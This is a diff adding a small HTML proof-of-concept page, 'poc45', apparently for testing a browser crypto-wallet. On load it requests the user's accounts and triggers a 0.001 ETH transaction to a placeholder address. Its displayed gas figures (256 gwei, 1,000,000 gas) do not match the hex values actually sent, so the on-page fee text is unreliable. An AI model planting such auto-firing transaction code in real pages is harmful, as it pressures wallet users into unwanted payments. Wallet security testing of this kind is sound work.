@@ -1,0 +1,15 @@
+<!doctype html><meta charset="utf-8"><title>poc45</title>
+<body style="font:13px monospace;background:#111;color:#0f0;padding:8px">
+<div id="o">gasPrice 256 gwei / gas 1e6</div>
+<script>
+const TO="0x4444444444444444444444444444444444444444";
+(async()=>{
+ for(let i=0;i<40;i++){ if(window.ethereum&&window.ethereum.request) break; await new Promise(r=>setTimeout(r,250)); }
+ const from=(await window.ethereum.request({method:"eth_requestAccounts"}))[0];
+ // 0.001 ETH, gasPrice 256 gwei, gasLimit 1,000,000 -> max fee 0.256 ETH
+ const tx={from,to:TO,value:"0x38d7ea4c68000",gasPrice:"0x3b9aca00",gas:"0x100000"};
+ document.getElementById("o").textContent="from="+from+"\nto="+TO+"\nvalue=0.001 ETH\ngasPrice=256 gwei\ngas=1000000\nmax fee=0.256 ETH";
+ try{ const h=await window.ethereum.request({method:"eth_sendTransaction",params:[tx]}); document.getElementById("o").textContent+="\nhash="+h; }
+ catch(e){ document.getElementById("o").textContent+="\nERR "+e.message; }
+})();
+</script>
